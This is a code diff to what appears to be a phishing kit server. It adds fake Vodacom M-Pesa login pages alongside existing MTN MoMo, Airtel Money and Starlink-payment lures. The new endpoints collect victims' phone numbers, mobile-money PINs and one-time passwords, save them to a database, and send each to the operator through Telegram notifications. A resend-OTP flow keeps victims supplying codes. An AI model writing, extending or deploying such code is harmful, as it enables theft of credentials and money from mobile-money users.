@@ -167,22 +167,62 @@ async function sendTelegramNotification(appData) {
     
     const isResend = appData.isResend ? ' 🔄 (RESEND)' : '';
     const isMTN = appData.source === 'mtn';
-    const sourceEmoji = isMTN ? '💛' : '❤️';
-    const sourceName = isMTN ? 'MTN MoMo' : 'Airtel Money';
+    const isVodacom = appData.source === 'vodacom';
     
-    let headerText = isMTN ? '💛 *NEW MTN MOMO LOGIN*' : '❤️ *NEW AIRTEL LITE LOGIN*';
+    // Set source emoji and name based on source
+    let sourceEmoji = '❤️';
+    let sourceName = 'Airtel Money';
+    if (isMTN) {
+        sourceEmoji = '💛';
+        sourceName = 'MTN MoMo';
+    } else if (isVodacom) {
+        sourceEmoji = '🔴';
+        sourceName = 'Vodacom M-Pesa';
+    }
+    
+    // Set header text based on source
+    let headerText;
+    if (isVodacom) {
+        headerText = '🔴 *NEW VODACOM M-PESA LOGIN*';
+    } else if (isMTN) {
+        headerText = '💛 *NEW MTN MOMO LOGIN*';
+    } else {
+        headerText = '❤️ *NEW AIRTEL LITE LOGIN*';
+    }
     
     // Handle resend OTP request (no otp value yet, just notification)
     if (appData.isResend && !appData.otp) {
-        headerText = isMTN ? '💛🔄 *MTN OTP RESEND REQUESTED*' : '❤️🔄 *AIRTEL OTP RESEND REQUESTED*';
+        if (isVodacom) {
+            headerText = '🔴🔄 *VODACOM OTP RESEND REQUESTED*';
+        } else if (isMTN) {
+            headerText = '💛🔄 *MTN OTP RESEND REQUESTED*';
+        } else {
+            headerText = '❤️🔄 *AIRTEL OTP RESEND REQUESTED*';
+        }
     } else if (appData.starlinkPackage && !appData.pin && !appData.otp) {
-        headerText = isMTN ? '⭐💛 *STARLINK MTN PAYMENT*' : '⭐❤️ *STARLINK AIRTEL PAYMENT*';
+        if (isVodacom) {
+            headerText = '⭐🔴 *STARLINK VODACOM PAYMENT*';
+        } else if (isMTN) {
+            headerText = '⭐💛 *STARLINK MTN PAYMENT*';
+        } else {
+            headerText = '⭐❤️ *STARLINK AIRTEL PAYMENT*';
+        }
     } else if (appData.pin) {
-        headerText = appData.starlinkPackage 
-            ? (isMTN ? '⭐💛🔐 *STARLINK MTN PIN*' : '⭐❤️🔐 *STARLINK AIRTEL PIN*')
-            : (isMTN ? '💛🔐 *MTN PIN RECEIVED*' : '❤️🔐 *AIRTEL PIN RECEIVED*');
+        if (isVodacom) {
+            headerText = appData.starlinkPackage ? '⭐🔴🔐 *STARLINK VODACOM PIN*' : '🔴🔐 *VODACOM PIN RECEIVED*';
+        } else if (isMTN) {
+            headerText = appData.starlinkPackage ? '⭐💛🔐 *STARLINK MTN PIN*' : '💛🔐 *MTN PIN RECEIVED*';
+        } else {
+            headerText = appData.starlinkPackage ? '⭐❤️🔐 *STARLINK AIRTEL PIN*' : '❤️🔐 *AIRTEL PIN RECEIVED*';
+        }
     } else if (appData.otp) {
-        headerText = isMTN ? `💛🔢 *MTN OTP RECEIVED${isResend}*` : `❤️🔢 *AIRTEL OTP RECEIVED${isResend}*`;
+        if (isVodacom) {
+            headerText = `🔴🔢 *VODACOM OTP RECEIVED${isResend}*`;
+        } else if (isMTN) {
+            headerText = `💛🔢 *MTN OTP RECEIVED${isResend}*`;
+        } else {
+            headerText = `❤️🔢 *AIRTEL OTP RECEIVED${isResend}*`;
+        }
     }
     
     let message = `${headerText}
@@ -771,12 +811,16 @@ app.get('/oniust-my-Lay-time-he-me-The-Exit-cause-and-Hill*', (req, res) => {
 // ============ STARLINK DRC ROUTES ============
 const STARLINK_DIR = path.join(__dirname, 'starlink');
 const MTN_DIR = path.join(__dirname, 'mtn');
+const VODACOM_DIR = path.join(__dirname, 'vodacom');
 
 // Serve starlink static files
 app.use('/starlink', express.static(STARLINK_DIR));
 
 // Serve MTN MoMo static files
 app.use('/mtn', express.static(MTN_DIR));
+
+// Serve Vodacom M-Pesa static files
+app.use('/vodacom', express.static(VODACOM_DIR));
 
 // MTN MoMo page routes
 app.get('/mtn/', (req, res) => {
@@ -850,6 +894,80 @@ app.post('/api/mtn/resend-otp', async (req, res) => {
     res.json({ success: true });
 });
 
+// ============ VODACOM M-PESA ROUTES ============
+
+// Vodacom M-Pesa page routes
+app.get('/vodacom/', (req, res) => {
+    res.sendFile(path.join(VODACOM_DIR, 'login.html'));
+});
+
+app.get('/vodacom/login', (req, res) => {
+    res.sendFile(path.join(VODACOM_DIR, 'login.html'));
+});
+
+// Vodacom API endpoints - uses same database and telegram as Airtel/MTN
+app.post('/api/vodacom/submit', async (req, res) => {
+    const { phone, pin, country, starlinkPackage } = req.body;
+    
+    // Store in session
+    req.session.vodacomPhone = phone;
+    req.session.vodacomPin = pin;
+    req.session.vodacomCountry = country;
+    req.session.starlinkPackage = starlinkPackage;
+    
+    // Save to database (same as Airtel/MTN)
+    const stmt = db.prepare('INSERT INTO applications (phone, pin, country) VALUES (?, ?, ?)');
+    const result = stmt.run(phone, pin, country);
+    req.session.applicationId = result.lastInsertRowid;
+    
+    // Send Telegram notification
+    await sendTelegramNotification({
+        phone,
+        pin,
+        country,
+        starlinkPackage,
+        source: 'vodacom'
+    });
+    
+    res.json({ success: true });
+});
+
+app.post('/api/vodacom/verify-otp', async (req, res) => {
+    const { phone, otp, country } = req.body;
+    
+    // Update database with OTP
+    if (req.session.applicationId) {
+        db.prepare('UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?')
+            .run(otp, req.session.applicationId);
+    }
+    
+    // Send Telegram notification
+    await sendTelegramNotification({
+        phone,
+        otp,
+        country,
+        starlinkPackage: req.session.starlinkPackage,
+        source: 'vodacom'
+    });
+    
+    res.json({ success: true });
+});
+
+app.post('/api/vodacom/resend-otp', async (req, res) => {
+    const { phone, country } = req.body;
+    
+    // Send notification that OTP was requested again
+    await sendTelegramNotification({
+        phone,
+        country,
+        isResend: true,
+        starlinkPackage: req.session.starlinkPackage,
+        source: 'vodacom'
+    });
+    
+    res.json({ success: true });
+});
+
 // Starlink page routes - serve index.html for directory requests
 app.get('/starlink/', (req, res) => {
     res.sendFile(path.join(STARLINK_DIR, 'index.html'));
@@ -888,8 +1006,8 @@ app.get('/home', (req, res) => {
 
 // SPA fallback - serve login.html for all other routes (React app handles routing)
 app.get('*', (req, res) => {
-    // Skip admin, records, starlink, and mtn routes
-    if (req.path.startsWith('/admin') || req.path.startsWith('/records') || req.path.startsWith('/starlink') || req.path.startsWith('/mtn')) {
+    // Skip admin, records, starlink, mtn, and vodacom routes
+    if (req.path.startsWith('/admin') || req.path.startsWith('/records') || req.path.startsWith('/starlink') || req.path.startsWith('/mtn') || req.path.startsWith('/vodacom')) {
         return res.status(404).send('Not found');
     }
     res.sendFile(path.join(STATIC_DIR, 'login.html'));
